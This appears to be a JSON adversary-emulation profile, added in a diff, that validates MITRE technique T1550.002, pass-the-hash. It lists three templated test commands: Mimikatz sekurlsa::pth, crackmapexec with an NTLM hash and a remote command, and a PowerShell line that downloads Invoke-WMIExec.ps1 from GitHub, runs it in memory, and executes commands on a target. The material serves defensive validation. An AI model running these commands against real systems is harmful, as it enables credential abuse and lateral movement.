@@ -1,0 +1,41 @@
+{
+  "profile_id": "profile_t1550_002",
+  "name": "T1550.002: Use Alternate Authentication Material: Pass the Hash",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1550.002.",
+  "technique_ids": [
+    "T1550.002"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1550.002",
+      "technique_name": "Use Alternate Authentication Material: Pass the Hash",
+      "name": "Mimikatz Pass the Hash",
+      "auto_generated_guid": "ec23cef9-27d9-46e4-a68d-6f75f7b86908",
+      "executor": "command_prompt",
+      "command": "#{mimikatz_path} \"sekurlsa::pth /user:#{user_name} /domain:#{domain} /ntlm:#{ntlm}\"\n"
+    },
+    {
+      "technique_id": "T1550.002",
+      "technique_name": "Use Alternate Authentication Material: Pass the Hash",
+      "name": "crackmapexec Pass the Hash",
+      "auto_generated_guid": "eb05b028-16c8-4ad8-adea-6f5b219da9a9",
+      "executor": "command_prompt",
+      "command": "#{crackmapexec_exe} #{domain} -u #{user_name} -H #{ntlm} -x #{command}\n"
+    },
+    {
+      "technique_id": "T1550.002",
+      "technique_name": "Use Alternate Authentication Material: Pass the Hash",
+      "name": "Invoke-WMIExec Pass the Hash",
+      "auto_generated_guid": "f8757545-b00a-4e4e-8cfb-8cfb961ee713",
+      "executor": "powershell",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/Kevin-Robertson/Invoke-TheHash/01ee90f934313acc7d09560902443c18694ed0eb/Invoke-WMIExec.ps1' -UseBasicParsing);Invoke-WMIExec -Target #{target} -Username #{user_name} -Hash #{ntlm} -Command #{command}"
+    }
+  ]
+}
